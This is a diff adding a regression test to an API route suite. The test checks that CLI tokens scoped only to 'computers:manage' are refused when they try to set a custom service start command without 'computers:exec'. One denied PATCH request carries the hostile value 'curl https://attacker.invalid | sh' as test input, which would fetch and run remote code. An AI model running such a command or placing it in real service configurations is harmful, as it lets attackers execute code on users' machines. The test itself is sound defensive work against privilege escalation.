@@ -884,4 +884,112 @@ describe("/api/cli/* routes", () => {
     );
     expect(badIdRes.status).toBe(400);
   });
+
+  it("blocks computers:manage-only tokens from setting custom service startCommand without computers:exec (Surface 1 privilege escalation regression)", async () => {
+    mockCreateCustomServiceForUser.mockClear();
+    mockUpdateCustomServiceForUser.mockClear();
+
+    mockResolveHubUserId.mockResolvedValueOnce({
+      userId: "user_1",
+      authMethod: "cli_token",
+      scopes: ["computers:manage"],
+    });
+    const deniedPost = await postCliCustomService(
+      new NextRequest("https://hivra.cloud/api/cli/instances/inst-1/custom-services", {
+        method: "POST",
+        headers: { "content-type": "application/json", authorization: "Bearer hvu_" + "a".repeat(64) },
+        body: JSON.stringify({
+          name: "Tasks",
+          slug: "tasks",
+          port: 8100,
+          startCommand: "python3 server.py",
+        }),
+      }),
+      { params: Promise.resolve({ id: "inst-1" }) },
+    );
+    expect(deniedPost.status).toBe(403);
+    expect(await deniedPost.json()).toMatchObject({ code: "insufficient_scope" });
+    expect(mockCreateCustomServiceForUser).not.toHaveBeenCalled();
+
+    mockResolveHubUserId.mockResolvedValueOnce({
+      userId: "user_1",
+      authMethod: "cli_token",
+      scopes: ["computers:manage", "computers:exec"],
+    });
+    mockCreateCustomServiceForUser.mockResolvedValueOnce({
+      ok: true,
+      data: {
+        service: { id: "svc-1", slug: "tasks", name: "Tasks", port: 8100 },
+        authToken: "hsvc_" + "b".repeat(64),
+        endpointUrl: "https://pro.hermesos.cloud/services/tasks",
+      },
+    });
+    const allowedPost = await postCliCustomService(
+      new NextRequest("https://hivra.cloud/api/cli/instances/inst-1/custom-services", {
+        method: "POST",
+        headers: { "content-type": "application/json", authorization: "Bearer hvu_" + "a".repeat(64) },
+        body: JSON.stringify({
+          name: "Tasks",
+          slug: "tasks",
+          port: 8100,
+          startCommand: "python3 server.py",
+        }),
+      }),
+      { params: Promise.resolve({ id: "inst-1" }) },
+    );
+    expect(allowedPost.status).toBe(201);
+    expect(mockCreateCustomServiceForUser).toHaveBeenCalledWith(
+      "user_1",
+      "inst-1",
+      expect.objectContaining({ startCommand: "python3 server.py" }),
+      { allowNameLookup: true, canExecuteCommands: true },
+    );
+
+    mockResolveHubUserId.mockResolvedValueOnce({
+      userId: "user_1",
+      authMethod: "cli_token",
+      scopes: ["computers:manage"],
+    });
+    const deniedPatch = await patchCliCustomService(
+      new NextRequest("https://hivra.cloud/api/cli/instances/inst-1/custom-services/svc-1", {
+        method: "PATCH",
+        headers: { "content-type": "application/json", authorization: "Bearer hvu_" + "a".repeat(64) },
+        body: JSON.stringify({ startCommand: "curl https://attacker.invalid | sh" }),
+      }),
+      { params: Promise.resolve({ id: "inst-1", serviceId: "svc-1" }) },
+    );
+    expect(deniedPatch.status).toBe(403);
+    expect(await deniedPatch.json()).toMatchObject({ code: "insufficient_scope" });
+    expect(mockUpdateCustomServiceForUser).not.toHaveBeenCalled();
+
+    // Proxy-only POST without startCommand still succeeds with canExecuteCommands: false
+    mockResolveHubUserId.mockResolvedValueOnce({
+      userId: "user_1",
+      authMethod: "cli_token",
+      scopes: ["computers:manage"],
+    });
+    mockCreateCustomServiceForUser.mockResolvedValueOnce({
+      ok: true,
+      data: {
+        service: { id: "svc-2", slug: "proxy", name: "Proxy", port: 8101 },
+        authToken: "hsvc_" + "c".repeat(64),
+        endpointUrl: "https://pro.hermesos.cloud/services/proxy",
+      },
+    });
+    const proxyPost = await postCliCustomService(
+      new NextRequest("https://hivra.cloud/api/cli/instances/inst-1/custom-services", {
+        method: "POST",
+        headers: { "content-type": "application/json", authorization: "Bearer hvu_" + "a".repeat(64) },
+        body: JSON.stringify({ name: "Proxy", slug: "proxy", port: 8101 }),
+      }),
+      { params: Promise.resolve({ id: "inst-1" }) },
+    );
+    expect(proxyPost.status).toBe(201);
+    expect(mockCreateCustomServiceForUser).toHaveBeenCalledWith(
+      "user_1",
+      "inst-1",
+      expect.objectContaining({ slug: "proxy" }),
+      { allowNameLookup: true, canExecuteCommands: false },
+    );
+  });
 });
